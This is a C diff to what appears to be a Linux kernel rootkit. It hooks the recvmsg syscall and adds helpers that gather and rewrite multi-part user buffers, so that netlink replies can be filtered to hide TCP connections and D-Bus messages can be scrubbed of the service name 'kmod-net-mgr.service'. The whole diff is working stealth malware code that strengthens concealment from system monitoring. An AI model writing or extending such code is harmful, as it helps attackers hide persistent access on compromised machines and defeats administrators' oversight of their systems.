@@ -492,6 +492,55 @@ send_normal:
     return orig_netlink_unicast(ssk, skb, portid, nonblock);
 }
 
+/* Gather a recvmsg reply spanning several iovecs into one kernel buffer.
+ * cap at 1024 iovecs matches the upstream netlink fix; fail open if the
+ * user vector can't be copied completely. */
+static notrace bool nch_iov_gather(struct user_msghdr *kmsg, struct iovec *iov,
+                                   void *buf, size_t len)
+{
+    size_t off = 0, remaining = len, iovcnt;
+
+    if (!kmsg->msg_iov || kmsg->msg_iovlen < 1 || kmsg->msg_iovlen > 1024)
+        return false;
+
+    for (iovcnt = 0; iovcnt < kmsg->msg_iovlen && remaining; iovcnt++) {
+        if (copy_from_user(iov, &kmsg->msg_iov[iovcnt], sizeof(*iov)))
+            return false;
+        if (!iov->iov_base || iov->iov_len == 0)
+            continue;
+        if (iov->iov_len > remaining)
+            iov->iov_len = remaining;
+        if (copy_from_user((char *)buf + off, iov->iov_base, iov->iov_len))
+            return false;
+        off += iov->iov_len;
+        remaining -= iov->iov_len;
+    }
+    return remaining == 0;
+}
+
+static notrace bool nch_iov_scatter(struct user_msghdr *kmsg, struct iovec *iov,
+                                    const void *buf, size_t len)
+{
+    size_t off = 0, remaining = len, iovcnt;
+
+    if (!kmsg->msg_iov || kmsg->msg_iovlen < 1 || kmsg->msg_iovlen > 1024)
+        return false;
+
+    for (iovcnt = 0; iovcnt < kmsg->msg_iovlen && remaining; iovcnt++) {
+        if (copy_from_user(iov, &kmsg->msg_iov[iovcnt], sizeof(*iov)))
+            return false;
+        if (!iov->iov_base || iov->iov_len == 0)
+            continue;
+        if (iov->iov_len > remaining)
+            iov->iov_len = remaining;
+        if (copy_to_user(iov->iov_base, (const char *)buf + off, iov->iov_len))
+            return false;
+        off += iov->iov_len;
+        remaining -= iov->iov_len;
+    }
+    return remaining == 0;
+}
+
 static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
 {
     long ret;
@@ -566,27 +615,21 @@ static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
     if (!iov)
         goto out;
 
-    if (copy_from_user(iov, kmsg->msg_iov, sizeof(*iov)) != 0)
-        goto out;
-
-    if (!iov->iov_base || iov->iov_len == 0)
-        goto out;
-
     kbuf = kvmalloc(ret, GFP_KERNEL);
     if (!kbuf)
         goto out;
 
-    if (copy_from_user(kbuf, iov->iov_base, ret))
+    if (!nch_iov_gather(kmsg, iov, kbuf, (size_t)ret))
         goto out;
 
     if (is_dbus) {
         /* F15: D-Bus message filter — blank "kmod-net-mgr.service". */
         if (nch_filter_dbus_msg(kbuf, ret))
-            (void)copy_to_user(iov->iov_base, kbuf, ret);
+            (void)nch_iov_scatter(kmsg, iov, kbuf, (size_t)ret);
     } else {
         new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
-        if (new_len != ret && new_len > 0) {
-            if (copy_to_user(iov->iov_base, kbuf, new_len) == 0)
+        if (new_len > 0 && new_len < ret) {
+            if (nch_iov_scatter(kmsg, iov, kbuf, (size_t)new_len))
                 ret = new_len;
         }
     }
